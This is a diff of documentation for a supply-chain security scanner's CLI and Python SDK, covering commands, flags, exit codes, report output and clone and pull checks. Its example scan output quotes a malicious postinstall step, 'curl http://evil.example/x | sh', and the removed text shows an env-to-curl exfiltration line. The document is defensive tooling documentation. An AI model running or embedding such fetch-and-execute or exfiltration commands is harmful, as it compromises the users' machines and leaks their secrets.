@@ -2,311 +2,297 @@
 
 CLI, SDK, GitHub Action, CI integration, configuration and reporting.
 
+```
+  YOU / YOUR PIPELINE                        THE PACKAGE (one wheel, no runtime deps)
+  +------------------------+   argv    +--------------------------------------------------+
+  | shell, hook, CI job,   |---------->| cordon-scanner (CLI)       cordon_scanner (SDK)  |
+  | GitHub Action          |           |   a thin shell over the same engine              |
+  +------------------------+<----------|   exit code 0..4 + report files / stdout         |
+        ^                              +--------------------------------------------------+
+        |  Python import                          |
+        +-----------------------------------------+  Scanner, Config, PolicyGate, ...
+```
+
+The CLI and the SDK run the same engine; the CLI holds no detection logic.
+
 ---
 
-## 1. CLI design
+## 1. CLI
 
 ### 1.1 Command surface
 
-Shipping today:
-
 ```
-cordon-scanner scan [TARGET]                 scan a directory, file, archive, image, SBOM or host
-cordon-scanner clone URL [DIR]               clone, scanned from git's objects before checkout
-cordon-scanner pull [REMOTE] [BRANCH]        fetch, scan what would be merged, merge if it passes
-cordon-scanner review --base REF [TARGET]    what a dependency update adds, against a revision
-cordon-scanner inventory [TARGET]            print what the repository is, and why
-cordon-scanner deps [TARGET]                 dependency graph and per-package analysis
-cordon-scanner sbom generate                 CycloneDX or SPDX, and the AI bill of materials
-cordon-scanner report convert                re-render a saved JSON result in another format
-cordon-scanner rules list|show|test|diff     rule pack inspection and validation
-cordon-scanner config validate|explain|fetch-policy|policy-drift
-                                             configuration and organisation policy
-cordon-scanner baseline create|compare       baseline management
-cordon-scanner suppress list|add|prune       suppression lifecycle
-cordon-scanner guard verify|install|update   scanner self-integrity and git hooks (--global)
-cordon-scanner advisories sync               the advisory database (its age: intel status)
-cordon-scanner intel status|update           the signed threat-intel feed
-cordon-scanner bundle create|install         offline bundle for air-gapped use
-cordon-scanner login|logout|whoami           Cordon Cloud sign-in
-cordon-scanner runner                        Cloud scan jobs inside your network
-cordon-scanner agent inventory|report|mcp-approve
-                                             this machine's AI agents and MCP servers
-cordon-scanner completion <shell>            shell completion
+  cordon-scanner <command> [flags]                      (source: cordon-scanner --help)
+
+  +- SCAN AND INSPECT ----------+  +- POLICY ---------------------+  +- THREAT INTEL ----------+
+  | scan      folder, file,     |  | rules      list|test|show|   |  | advisories  sync        |
+  |           archive, package  |  |            diff|learned      |  | intel       status|     |
+  |           URL, image, host  |  | config     validate|explain|  |  |            update|      |
+  | clone     scan, then check  |  |            fetch-policy|     |  |            acquire      |
+  |           out               |  |            policy-drift      |  | bundle      create|     |
+  | pull      scan, then merge  |  | baseline   create|compare    |  |            verify|      |
+  | review    what an update   |  | suppress   list|add|prune    |  |            install      |
+  |           adds              |  | guard      verify|install|   |  | policy      pull        |
+  | inventory what the repo is  |  |            update|shims      |  | decide      JSON in/out |
+  | deps      graph + findings  |  | verify     is this install   |  | pr-comment  decisions   |
+  | sbom      generate          |  |            genuine           |  +-------------------------+
+  | report    convert           |  | notify     test channels     |
+  +-----------------------------+  +------------------------------+  +- AI AGENTS -------------+
+                                                                     | mcp  serve Cordon (MCP) |
+  +- INSTALL, CHECKED FIRST ----------------------------------+      | agent inventory|report| |
+  | npm pnpm yarn pip pip3 uv poetry cargo go gem bundler     |      |       mcp-approve|hook |
+  | dotnet dart flutter conda mamba composer mvn terraform    |      +-------------------------+
+  | tofu helm ansible-galaxy mix docker podman code codium    |
+  | cursor brew bazel bazelisk julia nix swift Rscript R pod  |      +- CLOUD ------------------+
+  | cabal gradle conan opam vcpkg                             |      | login logout whoami     |
+  +-----------------------------------------------------------+      | runner                  |
+                                                                     +-------------------------+
+  GENERAL: help, completion bash|zsh|fish
 ```
 
-`cordon-scanner scan --advisories PATH` replaces the bundled advisory database with an
-export of your own. The bundled set covers documented supply-chain incidents and
-is what makes `Category.VULNERABLE` and `Confidence.CONFIRMED` reachable at all;
-it is not a substitute for an advisory feed, and the flag is how a site with one
-uses it offline.
+Each install command (`cordon-scanner npm install ...`) scans what the package manager would
+fetch, then lets it proceed or refuses. `guard shims` writes small scripts named after each
+package manager into a directory, so a plain `npm install` goes through Cordon once that
+directory is first on `PATH`. `cordon-scanner help <command>` prints any command's help.
 
-Every command above ships. An earlier version of this section also listed `deps`,
-`suppress` and `completion` as designed and not yet implemented, after all three
-had shipped.
+Commands that change something: `guard`, `baseline create`, `suppress add|prune`, `clone`,
+`pull`, `bundle create|install`, `advisories sync`, `intel update`, `config fetch-policy`,
+`policy pull`. The rest read and report.
 
-The split is stated rather than left to the reader because the alternative has
-already cost something. An earlier version of this document listed the whole
-surface as one block, and `cordon-scanner baseline` sat in it — documented, with the
-`Baseline` class implemented, tested and exported from the SDK, and no command
-to reach it. The documented adoption path did not exist.
-
-A few verbs change something (`guard`, `baseline`, `suppress`, `clone`, `pull`); the rest are inspection.
-That ratio is deliberate — every additional mutating command is a new way to
-weaken the tool.
+There is no `--force`, no `--no-verify`, and no flag that runs a scan and exits 0 whatever it
+finds. The one way to accept a finding is a suppression, which is reviewable, expiring and
+recorded in the output.
 
 ### 1.2 `cordon-scanner scan`
 
 ```
-cordon-scanner scan [TARGET...]
-
-TARGET DEFAULTS to "." and may be repeated. Accepts:
-  ./path                directory
-  ./file.py             single file
-  ./pkg.tar.gz          archive (zip, tar*, whl, jar, nupkg, gem, crate, apk)
-  pkg:npm/left-pad@1.3.0   package URL -- designed, not yet implemented
-  -                     stdin
-
-SELECTION
-  --staged                    scan staged content from the git INDEX, not the worktree
-  --git-diff <REF>            scan only paths changed against REF
-  --since <REF>               alias for --git-diff
-  --include <glob>            restrict to paths matching (repeatable)
-  --exclude <glob>            skip paths matching (repeatable)
-  --project <path>            in a monorepo, scan only this project
-
-DETECTORS AND RULES
-  --detector <id>             enable only these (repeatable)
-  --no-detector <id>          disable (repeatable; org policy may forbid)
-  --rules <path>              additional rule pack (repeatable)
-  --profile <name>            strict | balanced | permissive | custom
-  --rule <id>                 run only this rule (repeatable; for triage)
-
-POLICY AND OUTPUT
-  --severity <level>          report at or above: info|low|medium|high|critical
-  --confidence <level>        report at or above: low|medium|high|confirmed
-  --fail-on <level|category>  build-failure threshold (repeatable)
-  --policy <file|url>         organisation policy (org layer); a URL must carry
-                              a #sha256= digest and needs --allow-network once
-  --allow-network             permit the one network operation there is:
-                              fetching a --policy URL. Never used for scanning
-  --baseline <file>           suppress findings present in the baseline
-  --format <fmt>[:<path>]     text|json|sarif|junit|markdown|github (repeatable)
-                              append :path to write that format to a file
-  --output <path>             shorthand for a single --format
-  --evidence <mode>           none|masked|full   (default masked)
-  --quiet / --verbose / --no-color
-  --progress <mode>           auto|always|never  (default auto)
-  --audit-log <path>          append one JSON line per scan (never file content)
-
-### Watching a scan run
-
-A scan of a large repository takes long enough that silence is
-indistinguishable from a hang, so `scan` draws a single self-rewriting line on
-**standard error**:
-
-```
-scanning    [###########---------]  312/521   60%  src/app/handlers.py
+  TARGET                     SOURCE (what bytes are read)             SELECTION
+  +--------------------+     +-----------------------------+
+  | ./dir  ./file      |---->| working tree                |<----  --include / --exclude GLOB
+  | archive            |     | git index    (--staged)     |<----  --staged | --tracked |
+  | pkg:<type>/n@v     |     | git tracked  (--tracked)    |       --git-diff REF
+  | pkg:docker/img@tag |     | git diff vs REF             |
+  | --host [ROOT]      |     | archive members, in memory  |
+  +--------------------+     +--------------+--------------+
+                                            |
+                                            v
+          config layers  ----->   +---------------------+   ----->  ScanResult
+          (policy, repo, flags)   | engine: detectors   |           findings, dependencies,
+                                  | + rule packs        |           stats, complete
+                                  +---------------------+                |
+                                                                         v
+        --baseline, --vex, suppressions ---->  PolicyGate  --->  exit code 0|1|4
+        --format FMT[:PATH] (repeat)  ---->    reporters  --->  stdout and files
 ```
 
-The phases are `identifying`, `reading`, `dependencies`, `scanning` and
-`graph`. Under `--jobs` above 1 the count advances as each batch of files comes
-back from the pool rather than per file, so it moves in steps.
+`TARGET` is one path (default `.`): a directory, a file, an archive, or a package URL
+(`pkg:npm/name@1.0.0`; npm, pypi, cargo, gem, nuget, golang, hex, pub, maven; `pkg:docker/...`
+for an image). A package or image URL needs `--online`. `--host` reads TARGET as the root of an
+installed system (default `/`), with `--home DIR` adding one user's own installs.
 
-`auto`, the default, draws it only when standard error is an interactive
-terminal and `CI` is unset -- a rewritten line in a log file becomes one
-unreadable row, and many CI runners allocate a pseudo-terminal that would
-otherwise defeat the check. `always` forces it, `never` suppresses it, and
-`--quiet` suppresses it whatever the mode.
+| Group | Flags |
+|---|---|
+| Selection | `--include GLOB`, `--exclude GLOB` (repeat); `--staged` (the git index, not the working tree), `--tracked`, `--git-diff REF` (one of the three); `--history` (blobs no longer in the tree, for secrets); `--no-expand` (do not open archives found in a directory) |
+| Detectors, rules | `--detector ID`, `--no-detector ID` (organisation policy may forbid it: exit 3), `--rules PATH`, `--advisories PATH` (JSON advisory database in place of the bundled one), `--rule-file RULES`, `--rule-module-data MODULE=FILE`, `--clamav SOCKET` |
+| Report and gate | `--severity LEVEL`, `--confidence LEVEL`, `--fail-on LEVEL` (one severity; default `high`), `--fail-on-incomplete`, `--hardening`, `--baseline PATH`, `--vex PATH`, `--config PATH`, `--policy PATH` |
+| Output | `--format FMT[:PATH]` / `-f` (repeat; `text json sarif junit markdown github codeclimate vex facts statement`), `--output PATH` / `-o` (single format only), `--evidence none\|masked\|hash_only` (default `masked`), `--quiet`, `--verbose`, `--no-color`, `--progress auto\|always\|never`, `--audit-log PATH` |
+| Execution | `--timeout SECONDS`, `--per-file-timeout SECONDS` (default 5; 0 none), `--jobs N` (0 or unset: automatic, at most 16), `--no-cache`, `--cache-dir PATH` |
+| Network | `--offline` (no network at all; `CORDON_OFFLINE=1` does the same), `--online` (registry lookups), `--allow-network` (only to fetch a `--policy` URL carrying `#sha256=`), `--registry-token URL=VARIABLE`, `--keyring FILE`, `--verify-secrets` (needs `--online`) |
+| Analysis | `--reachability`, `--compare-with PATH` (what this release adds over an earlier one), `--dependency-store DIR`, `--model SERVER`, `--judge MODEL`, `--judge-blocks`, `--judge-max-calls N` |
+| Notify, cloud | `--notify CHANNELS`, `--notify-on WHEN`, `--upload`, `--cloud-policy`, `--cloud-url URL` |
 
-It is on standard error because a report goes to standard output when
-`--output` is not given, so this stays out of the JSON or SARIF a pipeline
-parses:
+`cordon-scanner scan --help` is the full text of every flag. A flag that names an operator-only
+power (`--clamav`, `--rule-file`, `--judge`, `--keyring`, `--registry-token`) is never read from
+a repository's own configuration, because the scan target must not choose where its own bytes go.
 
-```bash
-cordon-scanner scan . --format json | jq '.findings | length'   # unaffected
+**Network, by default.** Unless `--offline` is given, a scan may fetch the signed threat-intel
+feed and the OSV records changed since the bundled database was built. Neither request names
+a package; both are the same for everyone. Registry lookups need `--online`. A scan using intel
+older than `scan.max_intel_age` is incomplete and says so (`OPERATIONAL.INTEL.STALE`).
+`CORDON_NO_ADVISORY_REFRESH=1` skips only the OSV refresh.
+
+**Watching a scan.** `scan` draws one self-rewriting line on standard error, never on standard
+output, so a JSON or SARIF report on stdout is unaffected:
+
+```
+  stderr:  scanning    [###########---------]  312/521   60%  src/app/handlers.py
+  stdout:  the report (when no --output / :PATH)
 ```
 
-Paths shown come from the repository being scanned and are escaped before they
-reach the terminal. A filename may legally contain an ANSI control sequence or
-a bidirectional override, and writing one out unescaped would let the scanned
-repository rewrite the scanner's own output.
+`auto` draws it only when stderr is a terminal and `CI` is unset; `always` forces it; `never`
+and `--quiet` suppress it. Paths come from the scanned repository and are escaped before they
+reach the terminal, so a filename holding an ANSI sequence cannot rewrite the output.
 
-EXECUTION
-  --jobs <n>                  worker processes (default: cpu_count, capped at 16)
-  --timeout <seconds>         total wall-clock budget
-  --max-file-size <bytes>
-  --cache <path> / --no-cache
-  --incremental               reuse cached results for unchanged content
-  --reachability              annotate vulnerable-dependency findings by whether
-                              first-party code imports the package; lowers (never
-                              drops) an unimported transitive one
-  --offline                   default; explicit for clarity in scripts
-  --allow-network             permit fetching a --policy URL, the one network
-                              operation there is. Scanning never uses it
-  --fail-on-incomplete        treat a degraded scan as a failure
-```
-
-**Design notes.**
-
-`--staged` is a *source selector*, not a filter, and it reads the git index
-(§ `01-ARCHITECTURE` §4). That is the whole point: the add-then-restore bypass is
-only closed if staged mode never touches the working tree.
-
-A destination attaches to its format with a colon, because CI almost always
-wants two outputs at once -- readable text on stdout and SARIF on disk:
+**Several outputs at once.** A destination attaches to its format with a colon:
 
 ```bash
 cordon-scanner scan . --format text --format sarif:cordon.sarif
 ```
 
-Two repeatable flags paired by position was the first design, and it is
-error-prone in a way that fails silently. The natural reading of
-`-f text -f sarif -o cordon.sarif` is that SARIF goes to the file; positional
-pairing sends the *text* report there instead, and writing a report to a path
-always succeeds, so nothing complains until something downstream tries to parse
-it. `--output` survives as a shorthand for the single-format case and is refused
-where it would be ambiguous.
+Two repeatable flags paired by position fail silently when misordered, so there are none.
+`--output` is the shorthand for a single format and is refused where it would be ambiguous.
 
-`--no-detector` exists but org policy can forbid it (T6). Attempting a forbidden
-disable is exit code 3, not a silent ignore.
+`--staged` is a source selector, not a filter: it reads the git index, so adding a poisoned file
+and restoring the clean one in the working tree does not slip past it. When it, `--tracked` or
+`--git-diff` cannot be honoured (not a git repository, an unknown REF) the scan fails with exit 3
+rather than falling back to the working tree.
 
-There is no `--no-verify`, no `--force`, and no flag that disables the scan while
-still exiting 0. The one escape hatch is the suppression file, which is
-reviewable, expiring, and recorded in the output.
-
-### 1.3 Exit codes — design and justification
+### 1.3 Exit codes
 
 ```
-0   Clean         Scan completed. No finding met the failure policy.
-1   Findings      Scan completed. At least one finding met the failure policy.
-2   Scanner error Cordon failed: I/O error, corrupt rule pack, internal fault.
-3   Config error  Invalid configuration, invalid policy, or a forbidden override.
-4   Incomplete    Scan degraded (timeout/limit) AND --fail-on-incomplete was set.
+                         scan finishes
+                              |
+          +---------+---------+----------+-----------+
+          |         |         |          |           |
+     no failure  failure   Cordon      bad config,  degraded scan
+     met         met       itself      policy or    and --fail-on-
+          |         |      failed      override     incomplete set
+          v         v         v          v           v
+          0         1         2          3           4
+        clean    findings  scanner     config     incomplete
+                            error      error
 ```
 
-**Why this shape.**
+- `if cordon-scanner scan .; then deploy; fi` is correct with no flags; any non-zero code fails safe.
+- 2 and 3 are separate so a pipeline can tell "the scanner broke" from "the configuration is wrong".
+- 4 exists because a timed-out scan treated as clean is a missed finding. It is opt-in
+  (`--fail-on-incomplete`, or `policy.fail_on_incomplete`) so a first run on a large repository
+  does not break the pipeline.
+- Codes are stable. Severity is never encoded in the exit code. 126, 127 and 128+N belong to the shell.
 
-- **0 and 1 are the only codes a normal gate distinguishes.** `if cordon-scanner scan .;
-  then deploy; fi` is correct with no flags. Every other code is a failure, so a
-  naive `!= 0` check is also correct and fails safe.
-- **2 and 3 are separated deliberately.** A pipeline that cannot tell "the scanner
-  broke" from "the code is bad" will eventually be configured to ignore both. 3
-  specifically means *a human made a mistake in configuration*, which is
-  actionable by a different person than 2.
-- **4 exists because silently treating a timed-out scan as clean is the
-  vulnerability.** It is opt-in rather than default, because making it default
-  would break pipelines on the first large repository and train people to add
-  `|| true` — which is worse than the failure it prevents.
-- **Codes are stable API.** New codes may be added; existing ones never change
-  meaning. Nothing above 4 will ever be used for a finding-severity distinction,
-  because encoding severity into the exit code (`1=low, 2=high`) collides with
-  every shell's convention and with codes 2 and 3 here.
-- **126/127/128+N are left to the shell.** Cordon never returns them.
-
-A two-code scheme (clean or not-clean) is the common starting point and it
-collapses three different situations into one: a real finding, a broken scanner,
-and a mistyped configuration key all become "the build is red". Once that
-happens, the fastest way to a green pipeline is to stop running the tool. Codes
-2, 3 and 4 exist so each situation reaches the person who can actually resolve
-it.
+`cordon-scanner verify` uses its own set (0 verified, 1 modified, 3 not a site-packages
+directory, 4 not verified); see `cordon-scanner verify --help`.
 
 ### 1.4 Human output
 
-Designed to be read in a terminal at 3 a.m. by someone who did not write the rule.
+`scan` prints each file's findings, the rule id, a one-line message and a summary. `-v` adds the
+evidence, the score derivation and the fix for each finding. A run over a package whose
+`postinstall` fetches and runs a remote script, with `-v`:
 
 ```
-cordon 1.0.0 · rulepack cordon-builtin 1.4.0 (sha256:9f3a1c…)
+cordon 0.7.0 - rulepack 0.2.0 (66a341720d910f35)
 
-CRITICAL  MALWARE.EXFIL.001                                    risk 92/100
-  frontend/package.json:14  ·  scripts.postinstall
-  confidence: high  ·  category: malicious  ·  detector: manifest
+CRITICAL MALWARE.INSTALL.FETCH_EXEC.001  risk 100/100
+  package.json:1
+  malicious - confidence high - detector manifest
 
-  The postinstall script reads environment variables and pipes them to a
-  remote host. This executes as your user on every install, before any
-  other control.
+  The 'postinstall' script downloads content and runs it. ...
 
-  evidence   scripts.postinstall = "node -e '…env…' | curl -X POST ██████████"
-             match sha256:4b1f2e8a…
+  evidence  postinstall: curl http://evil.example/x | sh
 
-  why        DECODE      not required
-             CREDENTIAL  process.env read           +12
-             EGRESS      curl to a non-registry host +10
-             CONTEXT     runs during install         +15
-             base(CRITICAL) 90 × 1.00(high) = 90 → clamped 92
+  why       base 90 x 1.00 confidence = 90
+            install_time +15 (executes during install or build, as the user, ...)
+            network_egress +10 (opens an outbound connection)
+            clamped -15 (raw score 115 clamped into 0-100)
+            total (clamped 0-100) = 100
 
-  fix        Remove the postinstall script. If a build step is genuinely
-             required, move it to an explicit, reviewed build command and
-             add the package to the build allowlist.
-
-  refs       https://cordonscan.com/rules/MALWARE.EXFIL.001
-
-────────────────────────────────────────────────────────────────────────────
- 1 critical   0 high   3 medium   0 low        2 suppressed   0 degraded
- 412 files · 1,204 dependencies · 2.1s · complete
- FAILED: 1 finding at or above the failure threshold (critical)
+  fix       Treat the host as compromised. Do not install this package. ...
 ```
 
-The `why` block is the risk score rendering itself (§ `01-ARCHITECTURE` §6.3). A
-score the user cannot reconstruct by hand is a score they will not trust, and a
-score they do not trust is one they will configure away.
+The `why` block is the risk score computed step by step (base, then one line per factor, then
+clamping). A score a reader cannot rebuild by hand is one they will not trust.
 
 ### 1.5 Other commands
 
-`cordon-scanner rules test` runs every rule's declared positive and negative cases. This
-is the mechanism that makes an inert rule impossible to ship. Detection rules
-fail silently by nature: a path filter that no longer matches, a pattern
-invalidated by a syntax change, an escaping error introduced in a refactor. The
-rule stops matching anything, the scan still succeeds, and the gate looks green
-precisely because the check is broken.
+```
+  rules test ----> runs every rule's declared positive and negative samples
+  rules diff BEFORE [AFTER] ----> added / removed / weakened rules
+        |                             a removed or weakened rule with provenance kind "incident"
+        |                             is marked PROTECTED and the command exits 1
+        v
+  rules list | show | learned
+```
 
-`cordon-scanner rules diff <ref>` fails if a rule with `provenance.kind: incident` was
-removed or weakened without an `INCIDENT-REVIEW` trailer in the commit.
-Incident-derived rules are the only ones known to have matched something that
-actually arrived, and they are also the easiest to lose: an opaque indicator with
-no obvious meaning is exactly what a well-intentioned cleanup deletes, and a
-refactor can drop one while the diff appears to show only an improvement.
+`rules test` is what makes an inert rule impossible to ship: a rule whose pattern stopped
+matching still lets the scan succeed, so only an executable sample catches it. `rules diff`
+compares two rule packs (files or directories; AFTER defaults to the packs built into the
+install).
 
-`cordon-scanner config explain` prints every effective setting with the layer it came
-from, which is how T6 stays auditable. `config fetch-policy URL#sha256=<hex>` verifies an
-organisation policy against its digest and caches it; `config policy-drift VENDORED
---published URL#sha256=<hex>` exits 1 when a vendored copy differs from what is published
-(tutorial 24).
+| Command | What it does |
+|---|---|
+| `config validate [PATH] [--policy PATH]` | Strict check of a configuration file; exit 0 or 3. |
+| `config explain [PATH] [--policy PATH]` | Every effective setting and the layer it came from. |
+| `config fetch-policy URL#sha256=<hex>` | Verify an organisation policy against its digest and keep it, so scans read it offline. |
+| `config policy-drift VENDORED --published URL#sha256=<hex>` | Exit 1 when a vendored policy copy differs from the published one (compared by digest). |
+| `baseline create\|compare [TARGET]` | Record current findings; report findings outside the record. Inside a repository a baseline covers tracked files unless `--all-files`. |
+| `suppress list\|add\|prune` | Manage the suppressions in the repository's config (below). |
+| `guard install [--global] [--force]` | Writes fail-closed `pre-commit`, `commit-msg`, `pre-push`, `post-checkout` and `post-merge` hooks. `--global` puts them in git's template directory so each new clone starts with them. |
+| `guard verify [--manifest-only]`, `guard update` | Check or regenerate the guard hash manifest. |
+| `clone URL [DIR]`, `pull [REMOTE] [BRANCH]` | See the flow below. |
+| `review --base REF [TARGET]` | Dependency graph against a revision: what each added, upgraded or downgraded package brings. `--online` fetches and compares each old and new release. `--format text\|markdown\|json\|github\|codeclimate\|bitbucket`. |
+| `sbom generate [--format cyclonedx\|spdx] [--ai] [--vulnerabilities]` | CycloneDX or SPDX; `--ai` writes the AI bill of materials (CycloneDX 1.6). |
+| `deps [--direct-only] [--online]` | Dependency graph with each package's findings beside it. |
+| `report convert PATH -f FMT` | Re-render a saved JSON result in another format, without re-scanning. |
+| `advisories sync [--only ECO...] [--os FAMILY...] [--bundle URL\|DIR]` | Refresh the local advisory data from OSV, or install a signed advisory bundle (Ed25519 verified before unpacking). |
+| `intel status\|update\|acquire` | Show the intel's source, serial and age; apply the signed feed now; fetch the release data a later offline scan compares against. |
+| `bundle create\|verify\|install` | Offline bundle (below). |
+| `verify [--online]` | Check this installation against its release (below). |
+| `notify test` | Send each configured channel a test message. |
+| `mcp`, `agent ...`, `decide`, `pr-comment`, `policy pull`, `runner`, `login`, `logout`, `whoami` | AI-agent, Cordon Cloud and decision commands; see `cordon-scanner help <command>` and the tutorials. |
 
-`cordon-scanner clone` and `cordon-scanner pull` check code from elsewhere before it
-reaches the working tree: the commit is read from git's object store against an empty
-scratch root, on Cordon's defaults and the operator's `--config` only, never a
-configuration the incoming code carries. A blocked clone is removed; a blocked pull is
-not merged. `guard install` adds `post-checkout` and `post-merge` hooks that undo a
-blocked clone, branch switch or merge, and `guard install --global` puts every hook in
-git's `init.templateDir` so each new clone starts with them (tutorial 22).
+`clone` and `pull` check code from elsewhere before it reaches the working tree:
 
-`cordon-scanner review --base REF` diffs the dependency graph against a revision and
-reports what each added, upgraded or downgraded package brings, and with `--online`
-compares each old and new release fetched from its registry (tutorial 21).
+```
+  clone URL                                       pull [REMOTE] [BRANCH]
+  +----------------------+                        +----------------------+
+  | clone, no checkout   |                        | fetch the branch     |
+  +----------+-----------+                        +----------+-----------+
+             v                                               v
+  +----------------------+  Cordon defaults and   +----------------------+
+  | scan the commit from |  the operator's        | scan the incoming    |
+  | git's object store   |  --config only, never  | commit; findings the |
+  +----+------------+----+  the incoming code's   | checkout had are not |
+       |            |                             | counted again        |
+   passes        blocked                          +----+------------+----+
+       v            v                                  |            |
+   check out   clone removed                       passes        blocked
+                                                       v            v
+                                          fast-forward (--merge    checkout left
+                                          allows a merge commit)   as it was
+```
 
-`cordon-scanner suppress list|add|prune` manages the suppressions in the repository's own
-config. `list` shows each one as active, expired or refused, with the reason. `add` holds a
-new entry to exactly the rules a scan applies when it reads one -- the rule must exist, a
-malicious rule cannot be suppressed, the justification and expiry rules and the organisation
-ceiling (`--policy`) all apply -- and refuses rather than writing an entry the next scan would
-reject. `prune` removes expired entries, with the comments written above them, and reports
-what it removed (`--dry-run` to preview). The file is edited as text so its comments survive,
-and every write is read back before it atomically replaces the original.
+Both block on `--fail-on SEVERITY` (default `critical`); anything malicious always blocks.
 
-`cordon-scanner scan pkg:<type>/<name>@<version> --online` fetches the archive the registry
-publishes (npm, PyPI, crates.io, RubyGems, NuGet, the Go proxy, Hex, pub and Maven
-Central), refuses it unless it matches the digest the
-registry publishes, and scans it in memory -- nothing is unpacked to disk, installed or run.
-`cordon-scanner deps` prints the dependency graph with each package's findings beside it, and
-`cordon-scanner completion bash|zsh|fish` prints a completion script built from the parser.
+`suppress add RULE PATH --justification TEXT [--expires YYYY-MM-DD | --days N]
+[--approved-by NAME]` holds a new entry to exactly the rules a scan applies when it reads one:
+the rule must exist, a malicious rule cannot be suppressed, the justification (at least 40
+characters), expiry and the organisation ceiling (`--policy`) all apply, and it refuses rather
+than writing an entry the next scan would reject. `--days` defaults to 30. `prune` removes
+expired entries and reports them (`--dry-run` previews). The file is edited as text so its
+comments survive, and every write is read back before it atomically replaces the original.
+
+`bundle create SOURCE -o PATH` packs a directory with a `MANIFEST.sha256`; `bundle verify`
+and `bundle install BUNDLE --into DIR` refuse a bundle with a modified, missing or extra file,
+a traversal member, a symlink or no manifest. See 04-OPERATIONS section 3.2.
+
+`cordon-scanner verify` checks the installed wheel's files against the package's own `RECORD`
+(offline: consistent, never "verified"). With `--online` it also checks the wheel's PEP 740
+provenance against PyPI and the release workflow's identity. `--target SITE_PACKAGES` verifies
+another installation.
 
 ---
 
-## 2. SDK / API design
+## 2. SDK
 
-The public surface is deliberately small. Everything not listed here is internal
-and may change in a minor release.
+```
+  your code
+     |
+     |  Scanner.for_target(path)      loads configuration as the CLI does:
+     v                                repository config under the organisation ceiling
+  +----------------------------------------------------------+
+  | Scanner                                                  |
+  |   .config  (Config)    .scan(path) -> ScanResult         |
+  |   .rules               .scan_host(root, home) -> ScanResult
+  |                        .inventory(path) -> Repository    |
+  +----------------------------+-----------------------------+
+                               | ScanResult (frozen)
+                               v
+  PolicyGate.evaluate(result, scanner.config.policy) -> Verdict
+        |                                   |
+     verdict.passed                  verdict.exit_code (ExitCode 0, 1 or 4)
+        v                                   v
+     carry on                    SystemExit(int(verdict.exit_code))
+```
 
 ```python
 from cordon_scanner import PolicyGate, Scanner
@@ -319,51 +305,48 @@ for finding in result.findings:
 
 verdict = PolicyGate.evaluate(result, scanner.config.policy)
 if not verdict.passed:
-    raise SystemExit(int(verdict.exit_code))     # 1 findings, 4 incomplete: the CLI's codes
+    raise SystemExit(int(verdict.exit_code))     # the CLI's codes
 ```
+
+`Scanner.for_target(target, *, config_path=None, policy_path=None, detectors=None, source=None,
+**overrides)` is the supported constructor. `Scanner(config)` skips the organisation ceiling and
+the withholding of powers from a configuration found inside the scan target; use it only for a
+`Config` you built on purpose.
 
 ### 2.1 Public objects
 
-| Object | Purpose | Stability |
-|---|---|---|
-| `Scanner` | Entry point. `for_target()` (loads configuration as the CLI does), `scan()`, `inventory()` | stable |
-| `Config` | Configuration. `default`, `from_file`, `from_dict`, `with_overrides`, `explain` | stable |
-| `ConfigResolver` | Loads a repository's configuration under an organisation policy, as `for_target` does | stable |
-| `Policy` / `OrgConstraints` | Thresholds, fail rules, suppressions; an organisation's ceiling | stable |
-| `PolicyGate` / `Verdict` | `PolicyGate.evaluate(result, policy)`: `passed`, `exit_code`, `reason`, `triggering` | stable |
-| `ScanResult` | `findings`, `dependencies`, `stats`, `complete`, `content_complete` | stable |
-| `Finding` / `Location` / `Evidence` / `RiskScore` | Frozen dataclasses, § `01-ARCHITECTURE` §3.3 | stable |
-| `Baseline` / `Suppression` | Known findings, and accepted ones with an expiry | stable |
-| `Rule` | Loaded rule metadata | stable |
-| `Repository` / `Project` / `Dependency` / `Hook` / `Capability` | Inventory types | stable |
-| `Severity` / `Confidence` / `Category` / `Scope` / `RedactionMode` / `ExitCode` | Enums | stable |
-| `Limits` / `ScanStats` | The bounds a scan works within; what it read and how long it took | stable |
-| `__version__` / `RULEPACK_VERSION` / `SCHEMA_VERSION` | The engine, rule pack and result schema versions | stable |
-| `CordonError` and subclasses | Typed errors mapped to exit codes: `ConfigError`, `DetectorError`, `LimitExceeded`, `PolicyViolationError`, `RulePackError`, `SourceError`, `UnsafePatternError` | stable |
+The public surface is `cordon_scanner.__all__`; a test holds this table to it. Anything else is
+internal and may change in a minor release.
 
-The list is `cordon_scanner.__all__`, and a test holds this table to it. Anything not in it is
-internal.
+| Object | Purpose |
+|---|---|
+| `Scanner` | `for_target()`, `scan()`, `scan_host()`, `inventory()`; attributes `config`, `rules` |
+| `Config` | `default`, `from_file`, `from_dict`, `with_overrides`, `explain`, `discover` |
+| `ConfigResolver` | Loads a repository's configuration under an organisation policy, as `for_target` does |
+| `Policy` / `OrgConstraints` | Failure thresholds; an organisation's ceiling |
+| `PolicyGate` / `Verdict` | `PolicyGate.evaluate(result, policy)` returns `Verdict(exit_code, reason, triggering)` with `.passed` |
+| `ScanResult` | `findings`, `dependencies`, `stats`, `complete`, `content_complete`, `advisory_complete`, `repository`, versions and hashes |
+| `Finding` / `Location` / `Evidence` / `RiskScore` | Frozen dataclasses |
+| `Baseline` / `Suppression` | Known findings; accepted ones with an expiry |
+| `Rule` | Loaded rule metadata |
+| `Repository` / `Project` / `Dependency` / `Hook` / `Capability` | Inventory types |
+| `Severity` / `Confidence` / `Category` / `Scope` / `RedactionMode` / `ExitCode` | Enums |
+| `Limits` / `ScanStats` | The bounds a scan works within; what it read and how long it took |
+| `__version__` / `RULEPACK_VERSION` / `SCHEMA_VERSION` | Engine, rule pack and result schema versions |
+| `CordonError` and subclasses | `ConfigError`, `DetectorError`, `LimitExceeded`, `PolicyViolationError`, `RulePackError`, `SourceError`, `UnsafePatternError` |
 
 ### 2.2 Guarantees
 
-- **Everything returned is immutable.** `Finding`, `Dependency` and the inventory
-  types are frozen dataclasses with `slots=True`. A caller cannot mutate a result
-  and re-serialise it as if it came from a scan.
-- **`Scanner` is reusable and thread-safe for `scan()`.** Rule compilation happens
-  once per `Scanner`, not per scan — this matters for a server embedding it.
-- **Bounded memory.** `limits.max_memory_bytes` caps the file content a scan
-  holds, reporting an `OPERATIONAL` finding and marking the scan incomplete when
-  it is reached. There is no streaming API: the engine discovers manifest hooks
-  during the collection pass, and those change the context every later finding
-  is scored against, so detection cannot begin until that pass completes. A
-  `stream()` method used to be documented here and ran the whole scan before
-  yielding anything.
-- **No global state.** No module-level registry mutation at import time; the
-  registry is constructed per `Scanner`. Two `Scanner`s with different configs can
-  coexist in one process.
-- **Deterministic ordering.** `result.findings` is sorted by
-  `(path, rule_id, fingerprint)` — never by completion order.
-- **`__all__` is the contract.** Anything not in `cordon_scanner.__all__` is internal.
